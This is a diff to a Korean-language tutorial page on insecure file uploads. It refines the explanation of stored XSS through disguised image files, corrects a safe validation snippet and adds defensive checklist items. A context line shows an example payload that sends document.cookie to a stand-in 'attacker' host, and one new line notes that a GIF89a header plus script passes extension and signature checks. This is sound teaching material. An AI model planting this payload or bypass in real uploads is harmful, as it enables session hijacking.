@@ -26,8 +26,9 @@
   <p>이름이 <code>cat.png</code>라고 해서 안의 내용이 그림인 것은 아닙니다. 아래 파일은 확장자만 그림이고, 내용은 스크립트입니다.</p>
   <code class="sqlbox">cat.png  <span class="cmt"># 이름은 그림, 내용은…</span>
 <span class="inj">&lt;script&gt;document.location='//attacker/'+document.cookie&lt;/script&gt;</span></code>
-  <p>서버가 올린 파일의 <strong>이름(확장자)만 믿거나</strong>, 내용을 <strong>그대로 브라우저에 보여 주면</strong>
-     이 스크립트가 실행됩니다. 이 실습의 취약한 버전은 올린 내용을 HTML로 그대로 그려, 저장형 XSS가 됩니다.</p>
+  <p>서버가 올린 파일을 <strong>HTML로 내려 주거나 페이지에 그대로 끼워 넣으면</strong> 이 스크립트가 실행됩니다.
+     (<code>image/png</code>처럼 이미지로 내려 주고 <code>X-Content-Type-Options: nosniff</code>를 붙이면 보통 실행되지 않습니다.)
+     이 실습의 취약한 버전은 올린 내용을 HTML로 그대로 그려, 저장형 XSS가 됩니다.</p>
   <div class="callout">
     <p>이 사이트의 업로드 실습은 올린 파일을 디스크에 저장하지 않고, 내용을 <strong>미리보기로만</strong> 그려 원리를 안전하게 체험합니다.</p>
   </div>
@@ -90,18 +91,18 @@ preview = f.read()
     <div class="panel good">
       <h3><span class="tag">안전</span> 확장자 + 시그니처 확인</h3>
       <pre>head = f.read(8)
-ext_ok = name.endswith(IMG_EXTS)
-magic_ok = head[:4] in IMG_MAGIC
+ext_ok = name.lower().endswith(IMG_EXTS)
+magic_ok = head.startswith(IMG_MAGIC)
 if not (ext_ok and magic_ok):
     reject()</pre>
     </div>
   </div>
   <ul class="checklist">
-    <li>확장자(허용 목록)와 파일 내용 시그니처를 <strong>둘 다</strong> 검사한다</li>
+    <li>확장자(허용 목록)와 파일 내용 시그니처를 <strong>둘 다</strong> 검사한다. 단, <code>GIF89a</code> 뒤에 스크립트를 붙이면 둘 다 통과하므로 이것만으로는 부족하다</li>
     <li>올린 파일은 웹에서 실행되지 않는 위치에 저장한다(웹 루트 밖)</li>
     <li>이름은 서버가 새로 정하고, 원래 확장자를 그대로 쓰지 않는다</li>
     <li>내려 줄 때 안전한 <code>Content-Type</code>과 <code>Content-Disposition: attachment</code>를 붙인다</li>
-    <li>크기 제한을 두고, 가능하면 이미지를 다시 인코딩해 숨은 코드를 제거한다</li>
+    <li>크기 제한을 두고, 이미지를 다시 인코딩해 숨은 코드를 제거하며 안전한 형식으로만 내려 준다</li>
   </ul>
 </section>
 
